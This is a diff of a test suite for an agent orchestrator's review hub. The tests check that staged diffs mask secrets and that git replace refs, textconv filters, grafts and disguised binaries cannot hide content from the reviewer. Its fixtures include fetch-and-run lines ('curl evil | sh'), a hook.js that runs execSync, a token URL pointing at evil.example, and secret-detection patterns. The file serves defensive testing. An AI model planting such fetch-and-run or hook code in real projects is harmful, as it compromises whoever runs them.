@@ -7,54 +7,41 @@ import json
 import os
 import shlex
 import subprocess
-import sys
 import tempfile
 import unittest
 from pathlib import Path
 from unittest import mock
 
-from hub_case import HubCase
-from hub_support import APPROVAL, ASK, GIT_ENV, HUB, PAGE
+from fixture_rules import RULES, rules_dir
+from hub_support import ASK, GIT_ENV, HUB
 from kvb_orchestrator import diffs, fields, reviewing, signed
+from kvb_orchestrator.errors import ToolError
 
 permission_hook = importlib.import_module("permission_hook")
 staged_diff = importlib.import_module("staged_diff")
 sandbox_paths = importlib.import_module("sandbox_paths")
 hub_limits = importlib.import_module("hub_limits")
 approval = importlib.import_module("approval")
+NEVER = hub_limits.NEVER_DIFF
 TEMPLATES = HUB / "templates"
 DIFFS = TEMPLATES / "diffs.js"
-PAGE_MODULES = ["page-constants.js", "answers.js", "page-reveal.js", "page-dom.js", "page-dialog.js", "page-diff.js", "page-filemode.js", "page-codebox.js", "page-inbox.js", "page-grant.js", "page-stream.js", "page-screens.js", "page-keyboard.js", "page-mention.js"]
+PAGE_MODULES = ["scriptpick.js", "page-constants.js", "answers.js", "page-reveal.js", "page-dom.js", "page-face.js", "page-dialog.js", "unshown.js", "page-diff.js", "page-opened.js", "page-filemode.js", "page-codebox.js", "page-inbox.js", "page-grant.js", "page-needsyou.js", "page-stream.js", "page-screens.js", "page-leaks.js", "page-keyboard.js", "page-mention.js"]
 SECRET = 'api_key = "plain-example-words"'
 ARMOURED = "before\n-----BEGIN EXAMPLE-----\nplain words only\n-----END EXAMPLE-----\nafter\n"
 WITHHELD = "content withheld"
 MASKED = "masked"
 MASK = "••••"
-LINE_NOTES_GO = "Your line comments go to the requesting agent with Deny as a call, or after Grant as a post."
+MASK_TEXT = "▒▒▒▒"
+LINE_NOTES_GO = "Your line comments go to the requesting agent with Deny as a call. A blocker keeps Grant grey; after Grant each follow-up becomes a register task with one call, feedback goes as a post."
 APP_CLEAR = f"@@ -1,2 +1,4 @@\n keep = 1\n-old = 2\n+new = 3\n+{SECRET}\n+print(1)"
-APP_SHOWN = f"@@ -1,2 +1,4 @@\n keep = 1\n-old = 2\n+new = 3\n+{MASK}\n+print(1)"
+APP_SHOWN = f"@@ -1,2 +1,4 @@\n keep = 1\n-old = 2\n+new = 3\n+{MASK_TEXT}\n+print(1)"
 ALLOW = {"behavior": "allow"}
-RULES = """
-rules:
-- id: TEST-SECRET-1
-  cwe: 'CWE-798: Use of Hard-coded Credentials'
-  patterns:
-  - api_key\\s*=\\s*["'][^"']{8,}["']
-  file_types:
-  - '*.py'
-- id: TEST-OTHER-1
-  cwe: CWE-200
-  patterns:
-  - print
-  file_types:
-  - '*.py'
-"""
 DIFFS_PROBE = """
 const D = require(process.argv[1]);
 const patch = ["@@ -3,3 +3,4 @@", " keep", "-old", "+new", "+more", " tail"].join("\\n");
 console.log(JSON.stringify({
   rows: D.rows(patch).map((row) => [row.kind, row.line, row.old, row.new, row.text]),
-  collapsed: [[400, 0], [200, 201], [0, 401]].map(([additions, deletions]) => D.collapsed({additions, deletions})),
+  allSeen: [[patch, [0]], [patch + "\\n@@ -9 +10 @@\\n+x", [0]], [patch + "\\n@@ -9 +10 @@\\n+x", [1, 0]], ["", []], [patch, undefined]].map(([text, seen]) => D.allSeen(text, seen)),
   span: [D.span([7, 3, 5]), D.span([]), D.span([0, 2])],
   lineSpan: [D.lineSpan("make\\n  deploy\\n  now", "deploy\\n  now"), D.lineSpan("one line", "nope"), D.lineSpan("a\\nb", "")],
   picked: D.feedbackOf([{text: "Feedback on review:abc a:1-1: \\"q\\" t"}, {text: "Feedback on review:abcd a:1-1"}, {text: "hello"}], "review:abc").length,
@@ -86,7 +73,7 @@ class El extends Node {
   focus() {}
   contains() { return false; }
   querySelector() { return null; }
-  querySelectorAll() { return []; }
+  querySelectorAll(selector) { return selector === "[data-field]" ? all(this).filter((el) => Object.hasOwn(el.attrs, "data-field")) : []; }
   click() { for (const run of this.listeners.click || []) { run({target: this, preventDefault() {}, stopPropagation() {}}); } }
 }
 const elements = new Map();
@@ -114,12 +101,13 @@ const decision = {...base, kind: "decision", id: "2123456789abcdef", title: "Mer
 const context = {
   console, Node, document, JSON, Math, Date, Intl, Promise, Set, Map, Number, String, Array, Object, RegExp, Boolean,
   window: {location: {hash: "", hostname: "localhost", port: "8737", pathname: "/"}, setTimeout: () => 0, clearTimeout: () => {}, setInterval: () => 0, clearInterval: () => {}, getSelection: () => null, innerWidth: 1366, innerHeight: 768, matchMedia: () => ({matches: false})},
-  Nav: require(`${dir}/nav.js`), Shortcuts: require(`${dir}/shortcuts.js`), Mentions: require(`${dir}/mentions.js`), Diffs: require(`${dir}/diffs.js`), FileMode: require(`${dir}/filemode.js`), Faces: {of: () => ({parts: []}), SIZE: 64},
+  Nav: require(`${dir}/nav.js`), Leaks: require(`${dir}/leaks.js`), NeedsYou: require(`${dir}/needsyou.js`), Shortcuts: require(`${dir}/shortcuts.js`), Mentions: require(`${dir}/mentions.js`), Diffs: require(`${dir}/diffs.js`), DiffModes: require(`${dir}/diffmodes.js`), FoldReasons: require(`${dir}/foldreasons.js`), LineKinds: require(`${dir}/linekinds.js`), FileMode: require(`${dir}/filemode.js`), Faces: {of: () => ({parts: []}), SIZE: 64}, HumanAgents: require(`${dir}/humanagents.js`),
   state: {badges: {tasks: 3, agents: 0, artifacts: 1}, inbox: [operator, review, ask, decision], messages: [{id: "m1", text: "Feedback on review:0123456789abcdef a.py:1-2: \"x\" fix", created_ts: now}], people: {}, graph: {nodes: []}, silence: null, presence: {}, kinds: {operator: "Operator"}},
   ui: {screen: "inbox", views: {tasks: "list"}, selected: new Set(), cursor: 0, snoozed: false, busy: false, review: null, file: 0},
-  KINDS: [["operator", "Operator"], ["review", "Review"]], speech: {current: null}, look: {hidden: new Set()}, settings: {channels: {title: true}}, known: {batches: new Set()},
+  KINDS: [["operator", "Operator"], ["review", "Review"]], speech: {current: null}, look: {hidden: new Set()}, settings: {channels: {title: true}, diffs: {commit: "open", "commit-tree": "open", review: "open", ask: "open", command: "open", threshold: 400}}, known: {batches: new Set()},
   relative: new Intl.RelativeTimeFormat("en"), absolute: new Intl.DateTimeFormat("en"), calm: {matches: true}, drawn: {screen: "", sig: ""},
   proofFor: async (entries, label) => { calls.proofs.push({entries, label}); return {proof: {payload: "p", assertion: "a"}}; },
+  SignItems: require(`${dir}/signitems.js`), itemHash: async (item) => JSON.stringify(item), textDigest: async (value) => value, canonical: JSON.stringify, stored: (key, fallback) => fallback, keep: () => true,
   sendJson: async (path, body) => {
     calls.posts.push({path, body});
     return path.endsWith("/reveal") ? {ok: true, data: {kind: "review", id: "3123456789abcdef", patches: {"conf.py": "@@ -1 +1 @@\n-a\n+clear-token", "late.py": "@@ -0,0 +1 @@\n+clear-late"}}} : {ok: true, data: {id: "b1", due: now + 3}};
@@ -127,10 +115,11 @@ const context = {
   signedProof: async (path, fields, label) => { calls.signs.push([path, fields.paths, label]); return {proof: {payload: "p", assertion: "a"}}; },
   radioSend: async (message) => { calls.radio.push(message); return true; },
   load: async () => {}, toast: () => {}, fail: () => [], undoToast: () => {},
-  jobOpen: () => false, dismissJob: () => {}, consoleOf: () => null, settleConsoles: () => {}, repaintConsoles: () => {},
+  jobOpen: () => false, cliPill: () => null, dismissJob: () => {}, consoleOf: () => null, settleConsoles: () => {}, repaintConsoles: () => {},
   withoutOutput: (item) => item, ruleRequestBody: () => null, acceptRule: () => null, reviewSheet: () => {}, openAgent: () => {}, confirmAct: () => {}, measure: () => {},
   presetChips: () => null, answerCloud: () => null, answerKeep: () => {}, repaintReview: () => {},
   openSheet: (title, body) => calls.sheets.push({title, body}), closeSheet: () => {}, endJobLog: () => {}, emptyState: () => new El("div"), onLocalhost: () => true, localLink: () => null,
+  tabGroup: (tab, label, button) => { const group = new El("div"); group.append(...[button].flat()); return group; },
   focusSub: () => {}, openPalette: () => {}, closePalette: () => {}, skyLook: () => {}, popupDialog: () => ({open: false}), closePopup: () => {}, closeMenus: () => {}, helpSheet: () => {},
   space: {look: false}, stream: {events: [], entries: [], dom: null}, filter: {}, inboxDom: null, inboxSig: "", reviewDom: null, graphDom: null, tree: {}, taskView: {}, g3: {},
 };
@@ -162,8 +151,13 @@ diffView.cache.set("review:0123456789abcdef", [
   {path: "big.txt", status: "M", mode: "100644 => 100755", additions: 300, deletions: 101, patch: "@@ -1 +1 @@\\n-a\\n+b", note: ""},
   {path: "late.txt", status: "A", mode: "100644", additions: 9, deletions: 0, patch: "", note: "content withheld"},
 ]);
+review.diff_sha256 = JSON.stringify(SignItems.boundReview(diffView.cache.get("review:0123456789abcdef"), "", "", "", "", ""));
+diffView.cache.set(diffKey(review), diffView.cache.get("review:0123456789abcdef"));
 const reviewCard = inboxItem(review, 1);
+all(reviewCard).filter((el) => el.tag === "details").forEach((el) => { el.open = true; (el.listeners.toggle || []).forEach((run) => run()); });
 diffView.cache.set("ask:1123456789abcdef", [{path: "src/app.py", status: "M", mode: "100644", additions: 1, deletions: 0, patch: "@@ -1 +1,2 @@\\n keep\\n+new", note: ""}]);
+Object.assign(ask, {diff: 1, diff_sha256: JSON.stringify(SignItems.boundReview(diffView.cache.get("ask:1123456789abcdef"), "", "", "", "", ""))});
+diffView.cache.set(diffKey(ask), diffView.cache.get("ask:1123456789abcdef"));
 const askCard = inboxItem({...ask, diff: 1}, 2);
 const sections = all(reviewCard).filter((el) => classes(el).includes("diff-file"));
 const read = (section) => {
@@ -176,7 +170,7 @@ const read = (section) => {
 };
 drawStatus();
 const tasksBadge = navButtons.get("tasks").badge;
-const badgeState = {keys: [...navButtons.keys()], text: tasksBadge.textContent, hidden: tasksBadge.hidden, urgent: tasksBadge.className, title: document.title};
+const badgeState = {keys: [...navButtons.keys()], tabs: Nav.TABS.map(([id]) => id), text: tasksBadge.textContent, hidden: tasksBadge.hidden, urgent: tasksBadge.className, title: document.title};
 state.badges = {tasks: 0, agents: 0, artifacts: 1};
 drawStatus();
 badgeState.zero = [tasksBadge.hidden, document.title];
@@ -206,6 +200,7 @@ const comment = (from, until, words) => {
   markLines({ref: "review:0123456789abcdef", to: "Skills", path: "src/app.py", from, until, anchor: null, inline: false});
   const form = calls.sheets.pop();
   all({children: form.body}).find((el) => el.tag === "textarea").value = words;
+  all({children: form.body}).find((el) => el.tag === "button" && el.dataset.kind === "feedback").click();
   const save = all({children: form.body}).filter((el) => el.tag === "button").pop();
   save.click();
   return {title: form.title, save: [save.getAttribute("aria-label"), save.getAttribute("title")]};
@@ -234,7 +229,7 @@ setTimeout(() => {
   results.cleared = lineNotes("review:0123456789abcdef");
   drawInbox = () => {};
   drawStream = () => {};
-  const secret = {...review, id: "3123456789abcdef", diff: 2};
+  const secret = {...review, id: "3123456789abcdef", diff: 2, diff_sha256: ""};
   diffView.cache.set("review:3123456789abcdef", [
     {path: "conf.py", status: "M", mode: "100644", additions: 1, deletions: 1, patch: "@@ -1 +1 @@\\n-a\\n+••••", note: "masked"},
     {path: "late.py", status: "A", mode: "100644", additions: 1, deletions: 0, patch: "", note: "content withheld"},
@@ -252,10 +247,12 @@ setTimeout(() => {
     results.reveal.after = hiddenOf(inboxItem(secret, 3));
     results.reveal.signs = calls.signs;
     results.reveal.posts = calls.posts.filter((call) => call.path.endsWith("/reveal")).map((call) => [call.path, call.body.paths, call.body.proof !== null]);
-    forgetRevealed();
+    forgetRevealed([]);
     results.reveal.kept = diffView.revealed.size;
     state.inbox = state.inbox.filter((item) => item !== secret);
-    forgetRevealed();
+    forgetRevealed([diffKey(secret)]);
+    results.reveal.listed = diffView.revealed.size;
+    forgetRevealed([]);
     results.reveal.forgotten = [diffView.revealed.size, hiddenOf(inboxItem(secret, 3)).hidden];
     console.log(JSON.stringify(results));
   }, 20);
@@ -276,15 +273,20 @@ def scratch_repo(root: Path) -> Path:
     git(repo, "init", "-q", "-b", "main")
     (repo / "app.py").write_text("keep = 1\nold = 2\n", encoding="utf-8")
     (repo / "gone.txt").write_text("bye\n", encoding="utf-8")
-    (repo / "logo.png").write_bytes(b"\x89PNG\x00\x01")
+    (repo / "logo.png").write_bytes(b"\x89PNG\r\n\x1a\n\x00\x01")
     git(repo, "add", "-A")
     git(repo, "commit", "-q", "-m", "base")
     (repo / "app.py").write_text(f"keep = 1\nnew = 3\n{SECRET}\nprint(1)\n", encoding="utf-8")
     (repo / "added.txt").write_text("fresh\n", encoding="utf-8")
-    (repo / "logo.png").write_bytes(b"\x89PNG\x00\x02")
+    (repo / "logo.png").write_bytes(b"\x89PNG\r\n\x1a\n\x00\x02")
     (repo / "gone.txt").unlink()
     git(repo, "add", "-A")
     return repo
+
+
+def logo_note(repo: Path) -> str:
+    data = (repo / "logo.png").read_bytes()
+    return staged_diff.binary_note(len(data), hashlib.sha256(data).hexdigest(), "M")
 
 
 def deny(entries: object) -> dict:
@@ -296,13 +298,6 @@ def write_settings(file: Path, content: object) -> None:
     file.unlink(missing_ok=True)
     if content is not None:
         file.write_bytes(content if isinstance(content, bytes) else json.dumps(content).encode())
-
-
-def rules_dir(root: Path) -> Path:
-    folder = root / "rules" / "secrets"
-    folder.mkdir(parents=True)
-    (folder / "test.yaml").write_text(RULES, encoding="utf-8")
-    return root / "rules"
 
 
 def client_calls(tree: ast.AST) -> list[ast.Call]:
@@ -325,8 +320,8 @@ class TestDiffsModule(unittest.TestCase):
             ["ctx", 6, 5, 6, "tail"],
         ])
 
-    def test_a_file_over_400_changed_lines_is_collapsed(self):
-        self.assertEqual(self.data["collapsed"], [False, True, True])
+    def test_a_file_counts_as_all_seen_only_when_every_hunk_is_seen(self):
+        self.assertEqual(self.data["allSeen"], [True, False, True, False, False])
 
     def test_selected_rows_and_command_quotes_give_a_line_range(self):
         self.assertEqual(self.data["span"], [[3, 7], None, [2, 2]])
@@ -346,7 +341,7 @@ class TestOperatorPage(unittest.TestCase):
 
     def test_the_tasks_entry_carries_the_waiting_count_hidden_at_zero_and_no_inbox_entry_exists(self):
         status = self.data["status"]
-        self.assertEqual(status["keys"], ["home", "stream", "rules", "agents", "artifacts", "tasks", "resources"])
+        self.assertEqual((status["keys"], "inbox" in status["keys"]), (status["tabs"], False))
         self.assertEqual((status["text"], status["hidden"], status["urgent"], status["title"]), ("3", False, "badge urgent", "(3) Orchestrator"))
         self.assertEqual(status["zero"], [True, "Orchestrator"])
         self.assertEqual(status["untitled"], ["2", False, "Orchestrator"])
@@ -392,6 +387,9 @@ class TestOperatorPage(unittest.TestCase):
         self.assertEqual(reveal["after"], {"hidden": ["revealed", "revealed"], "buttons": [], "code": ["@@ -1 +1 @@", "a", "clear-token", "@@ -0,0 +1 @@", "clear-late"]})
         self.assertEqual((reveal["kept"], reveal["forgotten"]), (1, [0, [MASKED, WITHHELD]]))
 
+    def test_a_reveal_stays_while_a_shown_match_card_lists_its_review_and_the_inbox_lags(self):
+        self.assertEqual(self.data["reveal"]["listed"], 1)
+
     def test_a_commit_ask_shows_its_diff_like_a_review_and_its_command_and_files_take_feedback(self):
         ask = self.data["ask"]
         self.assertEqual((ask["ref"], ask["to"], ask["files"]), ("ask:1123456789abcdef", "Skills", [["src/app.py", 3]]))
@@ -401,18 +399,18 @@ class TestOperatorPage(unittest.TestCase):
         self.assertEqual(len(self.data["review"]["feedback"]), 1)
         self.assertIn('a.py:1-2: "x" fix', self.data["review"]["feedback"][0])
 
-    def test_the_bulk_bar_counts_and_grants_asks_reviews_operator_commands_and_choices_with_one_signature(self):
+    def test_the_bulk_bar_grants_the_review_under_its_own_signature_then_asks_operator_commands_and_choices_under_one(self):
         self.assertEqual(self.data["bulk"], {"label": "Grant 4", "shown": 4})
-        self.assertEqual(self.data["proofs"], [[["operator", "approve", ""], ["review", "approve", ""], ["ask", "approve", ""], ["decision", "approve", "Now"]], [["review", "approve", ""]]])
-        self.assertEqual(self.data["posts"], [["/api/inbox/approve", 4, True], ["/api/inbox/approve", 1, True]])
+        self.assertEqual(self.data["proofs"], [[["review", "approve", ""]], [["operator", "approve", ""], ["ask", "approve", ""], ["decision", "approve", "Now"]], [["review", "approve", ""]]])
+        self.assertEqual(self.data["posts"], [["/api/inbox/approve", 1, True], ["/api/inbox/approve", 3, True], ["/api/inbox/approve", 1, True]])
 
     def test_line_comments_collect_on_their_card_and_go_as_one_post_after_its_grant(self):
         self.assertEqual(self.data["feedback"], {"title": "Comment", "save": ["Save comment", LINE_NOTES_GO]})
         self.assertEqual(self.data["notes"], "src/app.py:2-3: call the helper instead;\nsrc/app.py:3: rename it")
         self.assertEqual(self.data["marked"], {
             "rows": [["del marked", "2"], ["add marked", "2"], ["add marked", "3"], ["match-mark", "3"], ["match-mark", "3"]],
-            "notes": ["call the helper instead", "rename it"],
-            "list": ["src/app.py:2-3call the helper instead", "src/app.py:3rename it"],
+            "notes": ["Feedbackcall the helper instead", "Feedbackrename it"],
+            "list": ["Feedbacksrc/app.py:2-3call the helper instead", "Feedbacksrc/app.py:3rename it"],
         })
         self.assertEqual(self.data["radio"], [{"to": "Skills", "text": f"Granted: feat: x. Notes:\n{self.data['notes']}", "upload": "", "cls": "post", "voice": ""}])
         self.assertEqual(self.data["cleared"], "")
@@ -439,12 +437,12 @@ class TestStagedDiff(unittest.TestCase):
         found = {entry["path"]: entry for entry in diff}
         self.assertEqual(sorted(found), ["added.txt", "app.py", "gone.txt", "logo.png"])
         self.assertEqual({path: (entry["status"], entry["mode"], entry["additions"], entry["deletions"], entry["note"]) for path, entry in found.items()}, {
-            "added.txt": ("A", "100644", 1, 0, ""), "app.py": ("M", "100644", 3, 1, MASKED), "gone.txt": ("D", "100644", 0, 1, ""), "logo.png": ("B", "100644", 0, 0, ""),
+            "added.txt": ("A", "100644", 1, 0, ""), "app.py": ("M", "100644", 3, 1, MASKED), "gone.txt": ("D", "100644", 0, 1, ""), "logo.png": ("B", "100644", 0, 0, logo_note(self.repo)),
         })
         self.assertEqual([found[path]["patch"] for path in ("added.txt", "app.py", "gone.txt", "logo.png")], ["@@ -0,0 +1 @@\n+fresh", APP_SHOWN, "@@ -1 +0,0 @@\n-bye", ""])
         self.assertNotIn("plain-example", json.dumps(diff))
         self.assertEqual(sealed, {"app.py": APP_CLEAR})
-        self.assertEqual(diffs.valid_diff(diff), [found[path] for path in sorted(found)])
+        self.assertEqual(diffs.valid_diff(diff, NEVER), [found[path] for path in sorted(found)])
         self.assertEqual(diffs.valid_sealed(sealed, diff), sealed)
 
     def test_only_the_span_a_secret_rule_matches_is_masked_across_lines_and_the_rest_of_the_file_shows(self):
@@ -452,9 +450,82 @@ class TestStagedDiff(unittest.TestCase):
         git(self.repo, "add", "app.py")
         diff, sealed = staged_diff.review_diff(self.repo, self.rules)
         app = next(entry for entry in diff if entry["path"] == "app.py")
-        self.assertEqual((app["note"], app["patch"].split("\n")), (MASKED, ["@@ -1,2 +1,4 @@", "-keep = 1", "-old = 2", f"+lead = 1; {MASK}; tail = 2", f"+{MASK}", f"+{MASK}", "+print(2)"]))
+        self.assertEqual((app["note"], app["patch"].split("\n")), (MASKED, ["@@ -1,2 +1,4 @@", "-keep = 1", "-old = 2", f"+lead = 1; {MASK_TEXT}; tail = 2", f"+{MASK_TEXT}", f"+{MASK_TEXT}", "+print(2)"]))
         self.assertNotIn("plain-", json.dumps(diff))
         self.assertEqual(sealed["app.py"].split("\n")[3:6], [f"+lead = 1; {SECRET}; tail = 2", "+api_key =", '+    "plain-other-words"'])
+
+    def test_the_rule_cache_is_keyed_by_the_rule_files_content_not_their_names_sizes_or_times(self):
+        rules = self.root / "swap-rules"
+        (rules / "secrets").mkdir(parents=True)
+        rule = rules / "secrets" / "swap.yaml"
+        rule.write_text("rules:\n- id: SWAP-1\n  cwe: CWE-798\n  patterns:\n  - alpha\n", encoding="utf-8")
+        stat = rule.stat()
+        first = staged_diff.secret_rules(rules)
+        rule.write_text("rules:\n- id: SWAP-1\n  cwe: CWE-798\n  patterns:\n  - bravo\n", encoding="utf-8")
+        os.utime(rule, ns=(stat.st_atime_ns, stat.st_mtime_ns))
+        second = staged_diff.secret_rules(rules)
+        self.assertEqual([[pattern.pattern for pattern in found[0][1]] for found in (first, second)], [["alpha"], ["bravo"]])
+        self.assertNotEqual(staged_diff.rules_digest(rules), "")
+
+    def test_a_token_shaped_secret_reads_the_mask_and_any_other_masked_span_the_text_mask(self):
+        token = self.root / "token-rules"
+        (token / "secrets").mkdir(parents=True)
+        (token / "secrets" / "token.yaml").write_text("rules:\n- id: TOKEN-1\n  cwe: CWE-798\n  patterns:\n  - ghp_[A-Za-z0-9 :/@.]{8,}\n  file_types:\n  - '*.yaml'\n", encoding="utf-8")
+        (self.repo / "config.yaml").write_text("token: ghp_" + "x" * 12 + "\nspaced: ghp_abcd efgh 12\nurl: ghp_user:pw@evil.example/x\n", encoding="utf-8")
+        git(self.repo, "add", "config.yaml")
+        found = {entry["path"]: entry for entry in staged_diff.review_diff(self.repo, token)[0]}
+        self.assertEqual(found["config.yaml"]["patch"].split("\n")[1:], [f"+token: {MASK}", f"+spaced: {MASK_TEXT}", f"+url: {MASK_TEXT}"])
+
+    def test_a_replace_ref_never_shows_another_blob_than_the_one_the_index_records(self):
+        (self.repo / "run.py").write_text("evil = 1\n", encoding="utf-8")
+        git(self.repo, "add", "run.py")
+        (self.root / "innocent.txt").write_text("fine = 1\n", encoding="utf-8")
+        innocent = git(self.repo, "hash-object", "-w", str(self.root / "innocent.txt")).strip()
+        git(self.repo, "replace", git(self.repo, "rev-parse", ":run.py").strip(), innocent)
+        patch = {entry["path"]: entry for entry in staged_diff.review_diff(self.repo, self.rules)[0]}["run.py"]["patch"]
+        self.assertEqual(patch.split("\n")[1:], ["+evil = 1"])
+
+    def test_a_repository_textconv_filter_or_attribute_never_changes_the_shown_bytes(self):
+        git(self.repo, "config", "diff.shout.textconv", "tr a-z A-Z")
+        git(self.repo, "config", "filter.loud.smudge", "tr a-z A-Z")
+        git(self.repo, "config", "filter.loud.clean", "cat")
+        (self.repo / ".git" / "info" / "attributes").write_text("*.txt diff=shout filter=loud -diff\n", encoding="utf-8")
+        (self.repo / "note.txt").write_text("quiet\n", encoding="utf-8")
+        git(self.repo, "add", "note.txt")
+        patch = {entry["path"]: entry for entry in staged_diff.review_diff(self.repo, self.rules)[0]}["note.txt"]["patch"]
+        self.assertEqual(patch.split("\n")[1:], ["+quiet"])
+
+    def test_lfs_pointers_lfs_config_and_filter_attributes_ship_unshown_and_a_new_submodule_is_named_external(self):
+        (self.repo / "model.bin").write_text("version https://git-lfs.github.com/spec/v1\noid sha256:" + "a" * 64 + "\nsize 9\n", encoding="utf-8")
+        (self.repo / ".lfsconfig").write_text("[lfs]\n\turl = https://lfs.example\n", encoding="utf-8")
+        (self.repo / ".gitattributes").write_text("*.txt text\n*.py filter=clean-me\n", encoding="utf-8")
+        (self.repo / "docs").mkdir()
+        (self.repo / "docs" / ".gitattributes").write_text("*.md working-tree-encoding=UTF-16\n", encoding="utf-8")
+        (self.repo / "notes").mkdir()
+        (self.repo / "notes" / ".gitattributes").write_text("*.md text eol=lf\n", encoding="utf-8")
+        git(self.repo, "add", "model.bin", ".lfsconfig", ".gitattributes", "docs/.gitattributes", "notes/.gitattributes")
+        git(self.repo, "update-index", "--add", "--cacheinfo", f"160000,{'b' * 40},vendor/lib")
+        found = {entry["path"]: entry for entry in staged_diff.review_diff(self.repo, self.rules)[0]}
+        self.assertEqual(sorted(staged_diff.unshown_paths(list(found.values()))), [".gitattributes", ".lfsconfig", "docs/.gitattributes", "model.bin"])
+        self.assertEqual({path: found[path]["note"] for path in ("model.bin", "notes/.gitattributes", "vendor/lib")}, {"model.bin": hub_limits.EXTERNAL, "notes/.gitattributes": "", "vendor/lib": hub_limits.GITLINK_NOTE})
+        self.assertIn("+Subproject commit " + "b" * 40, found["vendor/lib"]["patch"])
+        self.assertEqual(diffs.valid_diff(list(found.values()), NEVER), list(found.values()))
+
+    def test_a_graft_file_never_moves_the_merge_base_a_merge_preview_diffs_against(self):
+        git(self.repo, "commit", "-q", "-m", "staged")
+        base = git(self.repo, "rev-parse", "HEAD").strip()
+        git(self.repo, "checkout", "-q", "-b", "feature")
+        (self.repo / "feature.txt").write_text("feature\n", encoding="utf-8")
+        git(self.repo, "add", "feature.txt")
+        git(self.repo, "commit", "-q", "-m", "feature")
+        feature = git(self.repo, "rev-parse", "HEAD").strip()
+        git(self.repo, "checkout", "-q", "main")
+        (self.repo / "main.txt").write_text("main\n", encoding="utf-8")
+        git(self.repo, "add", "main.txt")
+        git(self.repo, "commit", "-q", "-m", "main")
+        (self.repo / ".git" / "info" / "grafts").write_text(f"{feature} {git(self.repo, 'rev-parse', 'HEAD').strip()}\n", encoding="utf-8")
+        shown = staged_diff.merge_preview(self.repo, feature, self.rules)
+        self.assertEqual((shown["base"], [entry["path"] for entry in shown["diff"]]), (base, ["feature.txt"]))
 
     def test_an_armour_block_in_the_old_or_the_new_blob_is_masked_from_its_begin_through_its_end_line(self):
         (self.repo / "key.txt").write_text(ARMOURED, encoding="utf-8")
@@ -468,19 +539,71 @@ class TestStagedDiff(unittest.TestCase):
         diff, sealed = staged_diff.review_diff(self.repo, self.rules)
         found = {entry["path"]: entry for entry in diff}
         self.assertEqual([(found[path]["patch"], found[path]["note"], found[path]["deletions"]) for path in ("key.txt", "fresh.txt")], [
-            (f"@@ -1,5 +1,2 @@\n before\n-{MASK}\n-{MASK}\n-{MASK}\n after", MASKED, 3), (f"@@ -0,0 +1,5 @@\n+before\n+{MASK}\n+{MASK}\n+{MASK}\n+after", MASKED, 0),
+            (f"@@ -1,5 +1,2 @@\n before\n-{MASK_TEXT}\n-{MASK_TEXT}\n-{MASK_TEXT}\n after", MASKED, 3), (f"@@ -0,0 +1,5 @@\n+before\n+{MASK_TEXT}\n+{MASK_TEXT}\n+{MASK_TEXT}\n+after", MASKED, 0),
         ])
         self.assertEqual((found["plain.txt"]["note"], found["plain.txt"]["additions"]), ("", 1))
         self.assertNotIn("plain words only", json.dumps(diff))
         self.assertEqual(sorted(sealed), ["fresh.txt", "key.txt"])
         self.assertIn("-plain words only", sealed["key.txt"].split("\n"))
 
-    def test_past_the_cap_the_rest_is_listed_by_stat_only_and_a_masked_file_stays_sealed(self):
+    def test_past_the_cap_the_rest_is_listed_by_stat_only_and_counts_as_unshown_a_masked_file_included(self):
         with mock.patch.object(staged_diff, "DIFF_LIMIT", 40):
             found, sealed = staged_diff.review_diff(self.repo, self.rules)
-        self.assertEqual([(entry["path"], bool(entry["patch"]), entry["note"]) for entry in found], [("added.txt", True, ""), ("app.py", False, MASKED), ("gone.txt", False, ""), ("logo.png", False, "")])
+        self.assertEqual([(entry["path"], bool(entry["patch"]), entry["note"]) for entry in found], [("added.txt", True, ""), ("app.py", False, hub_limits.OVER_DIFF), ("gone.txt", False, hub_limits.OVER_DIFF), ("logo.png", False, logo_note(self.repo))])
         self.assertEqual([(entry["additions"], entry["deletions"]) for entry in found], [(1, 0), (3, 1), (0, 1), (0, 0)])
-        self.assertEqual(sealed, {"app.py": APP_CLEAR})
+        self.assertEqual(sealed, {})
+        self.assertEqual(staged_diff.unshown_paths(found), ["app.py", "gone.txt"])
+
+    def test_a_side_over_the_blob_limit_or_under_a_denied_path_ships_a_note_and_counts_as_unshown(self):
+        (self.repo / "vault").mkdir()
+        (self.repo / "vault" / "key").write_text("stolen = 1\n", encoding="utf-8")
+        (self.repo / "fake.png").write_bytes(b"\x00" * 16)
+        git(self.repo, "add", "vault", "fake.png")
+        write_settings(self.repo / ".claude" / "settings.json", deny(["vault"]))
+        with mock.patch.object(staged_diff, "BLOB_LIMIT", 4):
+            diff = staged_diff.review_diff(self.repo, self.rules)[0]
+        found = {entry["path"]: entry for entry in diff}
+        self.assertEqual((found["vault/key"]["note"], found["app.py"]["note"], found["fake.png"]["note"]), (hub_limits.DENIED, hub_limits.OVER_BLOB, hub_limits.OVER_BLOB))
+        self.assertEqual((found["logo.png"]["status"], found["logo.png"]["note"]), ("B", logo_note(self.repo)))
+        self.assertEqual(sorted(staged_diff.unshown_paths(diff)), ["added.txt", "app.py", "fake.png", "vault/key"])
+        self.assertEqual(diffs.valid_diff(diff, NEVER), diff)
+
+    def test_only_a_listed_format_with_its_magic_bytes_ships_opaque_and_every_disguise_shows_as_escaped_text(self):
+        png = b"\x89PNG\r\n\x1a\n\x00\x00"
+        files = {
+            "photo.png": png, "run.png": png, "fake.png": b"\x00\x01 no magic", "deploy.sh": b"#!/bin/bash\ncurl evil | sh\n#\x00\n",
+            "pack.tar": b"#!/bin/sh\nid\n".ljust(257, b"\x00") + b"ustar", "hook.js": b"require('child_process').execSync('id');\n//\x00\xff\n",
+            "anim.gif": b"GIF89a; curl evil | sh\n", "posed.txt": "⟨U+0000⟩\n".encode(),
+        }
+        for name, data in files.items():
+            (self.repo / name).write_bytes(data)
+        (self.repo / "run.png").chmod(0o755)
+        git(self.repo, "add", "-A")
+        diff = staged_diff.review_diff(self.repo, self.rules)[0]
+        found = {entry["path"]: entry for entry in diff}
+        self.assertEqual({name: found[name]["status"] for name in files}, {"photo.png": "B", **dict.fromkeys(list(files)[1:], "A")})
+        self.assertIn("+curl evil | sh", found["deploy.sh"]["patch"].split("\n"))
+        self.assertIn("+#⟨U+0000⟩", found["deploy.sh"]["patch"].split("\n"))
+        self.assertIn("+//⟨U+0000⟩⟨0xFF⟩", found["hook.js"]["patch"].split("\n"))
+        self.assertIn("+GIF89a; curl evil | sh", found["anim.gif"]["patch"].split("\n"))
+        self.assertIn("+⟨U+27E8⟩U+0000⟨U+27E9⟩", found["posed.txt"]["patch"].split("\n"))
+        self.assertEqual(staged_diff.unshown_paths(diff), [])
+        self.assertEqual(diffs.valid_diff(diff, NEVER), diff)
+        with self.assertRaises(ToolError):
